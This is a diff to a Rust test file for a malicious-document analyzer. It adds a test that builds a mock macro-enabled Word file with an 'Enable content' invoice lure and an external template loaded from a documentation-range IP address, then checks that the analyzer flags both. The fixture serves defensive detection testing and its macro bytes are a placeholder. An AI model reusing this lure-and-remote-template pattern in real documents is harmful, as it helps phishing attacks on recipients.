@@ -281,6 +281,120 @@ fn an_rtf_file_is_known_by_its_content_and_analyzed() {
     );
 }
 
+/// A ZIP file with the given entries, stored as they are.
+fn zip(files: &[(&str, &[u8])]) -> Vec<u8> {
+    let mut data = Vec::new();
+    let mut directory = Vec::new();
+    for (name, content) in files {
+        let at = data.len() as u32;
+        // What both headers share: version, flags, method, time, date, checksum, sizes, name length, extra length
+        let mut shared = vec![20u8, 0, 0, 0, 0, 0];
+        shared.extend([0u8; 8]);
+        shared.extend((content.len() as u32).to_le_bytes());
+        shared.extend((content.len() as u32).to_le_bytes());
+        shared.extend((name.len() as u16).to_le_bytes());
+        shared.extend([0, 0]);
+
+        data.extend(b"PK\x03\x04");
+        data.extend(&shared);
+        data.extend(name.bytes());
+        data.extend(*content);
+
+        directory.extend(b"PK\x01\x02\x14\x00");
+        directory.extend(&shared);
+        directory.extend([0u8; 10]);
+        directory.extend(at.to_le_bytes());
+        directory.extend(name.bytes());
+    }
+    let directory_at = data.len() as u32;
+    data.extend(&directory);
+    data.extend(b"PK\x05\x06\x00\x00\x00\x00");
+    data.extend((files.len() as u16).to_le_bytes());
+    data.extend((files.len() as u16).to_le_bytes());
+    data.extend((directory.len() as u32).to_le_bytes());
+    data.extend(directory_at.to_le_bytes());
+    data.extend([0, 0]);
+    data
+}
+
+/// A Word document with macros and a template that is loaded from an address.
+fn word_with_macros() -> Vec<u8> {
+    let types = r#"<?xml version="1.0"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Override PartName="/word/document.xml" ContentType="application/vnd.ms-word.document.macroEnabled.main+xml"/></Types>"#;
+    let document = r#"<?xml version="1.0"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body><w:p><w:r><w:t>Enable content to read the invoice</w:t></w:r></w:p></w:body></w:document>"#;
+    let rels = r#"<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="http://198.51.100.7/login/t.dotm" TargetMode="External"/></Relationships>"#;
+    zip(&[
+        ("[Content_Types].xml", types.as_bytes()),
+        ("word/document.xml", document.as_bytes()),
+        ("word/_rels/settings.xml.rels", rels.as_bytes()),
+        ("word/vbaProject.bin", b"not a real project"),
+    ])
+}
+
+#[test]
+fn an_office_file_is_known_by_its_content_and_analyzed() {
+    let folder = folder("ooxml");
+    // The name says nothing here either
+    let file = folder.join("invoice.pdf");
+    fs::write(&file, word_with_macros()).unwrap();
+    let reports = folder.join("reports");
+
+    let output = analyzer()
+        .arg(&file)
+        .arg("-o")
+        .arg(&reports)
+        .output()
+        .unwrap();
+    assert!(output.status.success(), "{}", text(&output));
+    assert!(
+        text(&output).contains("Severity: high"),
+        "{}",
+        text(&output)
+    );
+
+    let report = json(&saved(&reports, ".json")[0]);
+    assert_eq!(report["file_type"], "ooxml");
+    let document = &report["document"];
+    assert_eq!(
+        document["description"],
+        "Word document (Office Open XML, macro-enabled)"
+    );
+    let mut ids: Vec<&str> = document["indicators"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|indicator| indicator["id"].as_str().unwrap())
+        .collect();
+    ids.sort_unstable();
+    assert_eq!(ids, ["remote_template", "vba_macros"]);
+    assert_eq!(
+        document["urls"],
+        serde_json::json!(["http://198.51.100.7/login/t.dotm"])
+    );
+
+    let written = fs::read_to_string(&saved(&reports, ".txt")[0]).unwrap();
+    assert!(
+        written.contains("Kind: Word document (Office Open XML, macro-enabled)")
+            && written.contains("vba_macros (found 1, weight 5)"),
+        "{written}"
+    );
+
+    // A ZIP file that is not an Office document is not taken for one
+    let other = folder.join("archive.docx");
+    fs::write(&other, zip(&[("readme.txt", b"hello")])).unwrap();
+    let output = analyzer()
+        .arg(&other)
+        .arg("-o")
+        .arg(&reports)
+        .output()
+        .unwrap();
+    assert!(!output.status.success());
+    assert!(
+        text(&output).contains("a ZIP file that is not an Office document"),
+        "{}",
+        text(&output)
+    );
+}
+
 #[test]
 fn a_folder_with_several_kinds_of_files_is_analyzed() {
     let folder = folder("kinds");
@@ -291,6 +405,7 @@ fn a_folder_with_several_kinds_of_files_is_analyzed() {
     )
     .unwrap();
     fs::write(folder.join("c.txt"), "left alone").unwrap();
+    fs::write(folder.join("d.docm"), word_with_macros()).unwrap();
     let reports = folder.join("reports");
 
     let output = analyzer()
@@ -312,7 +427,8 @@ fn a_folder_with_several_kinds_of_files_is_analyzed() {
             })
             .unwrap(),
     );
-    assert_eq!(batch["summary"]["total_files"], 2);
+    assert_eq!(batch["summary"]["total_files"], 3);
+    assert_eq!(batch["files"][2]["relative_path"], "d.docm");
     assert_eq!(batch["files"][1]["relative_path"], "b.rtf");
     assert_eq!(batch["files"][1]["url_count"], 1);
 }
